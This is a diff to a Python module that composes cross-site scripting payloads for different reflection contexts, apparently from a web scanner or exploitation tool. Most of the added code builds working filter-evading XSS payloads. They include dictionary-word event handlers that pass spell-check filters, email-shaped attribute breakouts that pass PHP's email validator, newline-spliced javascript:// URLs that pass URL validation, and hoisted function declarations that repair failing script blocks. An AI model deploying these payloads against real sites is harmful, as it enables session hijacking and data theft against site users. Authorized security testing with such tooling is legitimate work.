@@ -208,6 +208,29 @@ def _fix_atom(state: ComposeState, key: str, word: str, s: str) -> str:
     return word if state.kw.get(key, True) else split_str(word, s)
 
 
+# English-word handler/tag vocabulary for spell-check (dictionary) filters —
+# these tokens pass word validation where nonce-looking `onerror`/`onfocus`
+# tokens get rewritten or rejected (Brute Logic spell-checking case).
+_WORD_EVENTS = (
+    "oncut",
+    "oncopy",
+    "onblur",
+    "onshow",
+    "onplay",
+    "onhelp",
+    "ondrag",
+    "ondrop",
+    "onreset",
+    "onsubmit",
+    "onsearch",
+)
+_WORD_TAGS = (
+    ("title", "title_tag"),
+    ("form", "form_tag"),
+    ("main", "main_tag"),
+)
+
+
 # --- Per-context composition strategies --------------------------------------
 
 
@@ -585,6 +608,24 @@ def _compose_html(state: ComposeState) -> None:
                 "iframe srcdoc entity-encoded",
                 "special_attrs",
             )
+        # Spell-check vocabulary: nonce-looking handler probes all failed
+        # but English-word handlers survived — a dictionary/word filter that
+        # `onerror`/`onfocus` can never satisfy. Word handlers don't auto-
+        # fire, so these grade on executable position.
+        if not kw.get("onerror", True) and not kw.get("onfocus", True):
+            for tname, tkey in _WORD_TAGS:
+                if not kw.get(tkey):
+                    continue
+                for ev in _WORD_EVENTS:
+                    if not kw.get(ev):
+                        continue
+                    for fn in hfuncs[:fn_cap]:
+                        _add_candidate(
+                            state,
+                            f"<{tname} {marker} {ev}={_attr_val(state, fn)}>",
+                            f"word-vocabulary tag ({tname} {ev})",
+                            "body_direct",
+                        )
 
     elif (
         usable("<", state.scores)
@@ -769,6 +810,71 @@ def _compose_attr(state: ComposeState) -> None:
                         "attr_inject",
                     )
 
+    # Validated-format family (FILTER_VALIDATE_EMAIL): `"<inject>"@x.y` is a
+    # legal RFC 5321 quoted-local-part address — the `"` pair both breaks out
+    # of the attribute AND keeps the whole value email-shaped. PHP's
+    # validator rejects SPACES inside the quoted local part, so every
+    # injected separator must be `/`. Only for `"`-quoted values, and only
+    # when the `email_quote` probe survived (an unprobed or rejected probe
+    # leaves this family silent).
+    if (
+        quote == '"'
+        and state.q_ok
+        and state.kw.get("email_quote")
+        and state.kw.get("email_form", True)
+    ):
+        email_fns = [
+            f for f in hfuncs if '"' not in f and " " not in f
+        ]
+        if state.slash_ok:
+            for fn in email_fns[:fn_cap]:
+                _add_candidate(
+                    state,
+                    f'"/autofocus/onfocus={fn}"@x.y',
+                    "email-format attribute injection (quoted local-part)",
+                    "attr_inject",
+                )
+        if state.tags_ok:
+            for tag, ev, extra in _handler_variants(state):
+                if extra or not state.slash_ok:
+                    continue
+                for fn in email_fns[:fn_cap]:
+                    _add_candidate(
+                        state,
+                        f'"><{tag}/{marker}/{ev}={fn}>"@x.y',
+                        "email-format tag breakout (quoted local-part)",
+                        "breakout_tag",
+                    )
+
+    # Spell-check vocabulary: when every nonce-looking handler probe failed
+    # but English-word handlers survived, the filter is word-validation — a
+    # dictionary gate that `onerror`/`onfocus` can never satisfy. `oncut`
+    # et al. are interaction-bound, so these grade on executable position.
+    nonword_dead = not state.kw.get("onfocus", True) and not state.kw.get(
+        "onerror", True
+    )
+    if nonword_dead and any(state.kw.get(ev) for ev in _WORD_EVENTS):
+        for ev in _WORD_EVENTS:
+            if not state.kw.get(ev):
+                continue
+            for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
+                if state.space_ok:
+                    _add_candidate(
+                        state,
+                        f"{quote} {ev}={fn} x={quote}"
+                        if quote
+                        else f" {ev}={fn} accesskey=x",
+                        f"word-vocabulary attribute injection ({ev})",
+                        "attr_inject",
+                    )
+                elif state.slash_ok and quote:
+                    _add_candidate(
+                        state,
+                        f"{quote}/{ev}={fn}/x={quote}",
+                        f"slash-separated word-vocabulary attribute injection ({ev})",
+                        "attr_inject",
+                    )
+
 
 def _compose_attr_handler(state: ComposeState) -> None:
     marker = state.marker
@@ -876,6 +982,19 @@ def _compose_attr_url(state: ComposeState) -> None:
                     "data:text/javascript script src URL",
                     "protocol",
                 )
+    # Validated-format family (FILTER_VALIDATE_URL): `javascript://host` keeps
+    # the `scheme://reference` shape a URL validator demands — `%0A` decodes
+    # to a newline that terminates the `//host` line-comment and exposes the
+    # code. Emitted only when the `url_java` probe survived.
+    if state.kw.get("url_java") and state.kw.get("percent", True):
+        for fn in state.jfuncs[:fn_cap]:
+            for nl in ("%0A", "%0D", "%0D%0A"):
+                _add_candidate(
+                    state,
+                    f"javascript://x.y{nl}{fn}/*{marker}*/",
+                    f"url-validated javascript: URL ({nl} splice)",
+                    "protocol",
+                )
 
 
 def _compose_attr_srcdoc(state: ComposeState) -> None:
@@ -912,6 +1031,18 @@ def _compose_js_raw(state: ComposeState) -> None:
                 "raw JS close-call",
                 "js_string_exec",
             )
+    # ReferenceError fix (object hoisting): an undeclared identifier used by
+    # the enclosing script kills the whole block before our statement runs —
+    # a hoisted `function <name>(){}` declaration resolves it at parse time.
+    if state.hoist_names and semi_ok:
+        for name in state.hoist_names[:3]:
+            for fn in state.jfuncs[: state.fn_cap]:
+                _add_candidate(
+                    state,
+                    f";{fn};function {name}(){{}}//",
+                    f"raw JS hoisting fix (function {name})",
+                    "js_hoist",
+                )
 
 
 def _compose_js_template(state: ComposeState) -> None:
@@ -1218,6 +1349,28 @@ def _compose_js_string(state: ComposeState) -> None:
                     allow_chars=allow_esc,
                 )
 
+    # ReferenceError fix (object hoisting): the enclosing script references
+    # an identifier it never declares, so every statement — injected ones
+    # included — dies before running. An appended `function <name>(){}`
+    # declaration hoists to the top of the script block at parse time and
+    # resolves the earlier reference. Emitted independently of which
+    # breakout branch above ran — a `</script>` escape can dodge the dead
+    # block, but only this form repairs it.
+    if (
+        state.hoist_names
+        and kw.get("semicolon", True)
+        and state.q_ok
+        and quote
+    ):
+        for name in state.hoist_names[:3]:
+            for fn in jfuncs[:fn_cap]:
+                _add_candidate(
+                    state,
+                    f"{quote};{fn};function {name}(){{}}",
+                    f"in-string JS hoisting fix (function {name})",
+                    "js_hoist",
+                )
+
 
 def _compose_consuming(state: ComposeState) -> None:
     tag = state.ctx.split(":", 1)[1]
@@ -1317,6 +1470,8 @@ def compose(
     url_tag: str = "",
     url_attr: str = "",
     dom_url_sink: bool = False,
+    hoist_names: tuple[str, ...] | list[str] | None = None,
+    fmt_gate: str = "",
 ) -> list[dict[str, Any]]:
     """Assemble candidate payloads from grammar primitives for a reflection context."""
     kw_dict = kw or {}
@@ -1338,6 +1493,8 @@ def compose(
         url_tag=url_tag,
         url_attr=url_attr,
         dom_url_sink=dom_url_sink,
+        hoist_names=tuple(hoist_names or ()),
+        fmt_gate=fmt_gate,
     )
 
     state.tags_ok = usable("<", scores) and usable(">", scores)
@@ -1486,5 +1643,14 @@ def compose(
         strategy = _CONTEXT_STRATEGIES.get(ctx)
         if strategy is not None:
             strategy(state)
+
+    # Strict-format gate: the input validator discards any value that fails
+    # its grammar before reflection, so candidates must themselves carry
+    # the surviving format shape — `"..."@x.y` for FILTER_VALIDATE_EMAIL,
+    # `scheme://ref` for FILTER_VALIDATE_URL.
+    if state.fmt_gate == "email":
+        state.out = [c for c in state.out if c["payload"].endswith("@x.y")]
+    elif state.fmt_gate == "url":
+        state.out = [c for c in state.out if "://" in c["payload"]]
 
     return state.out
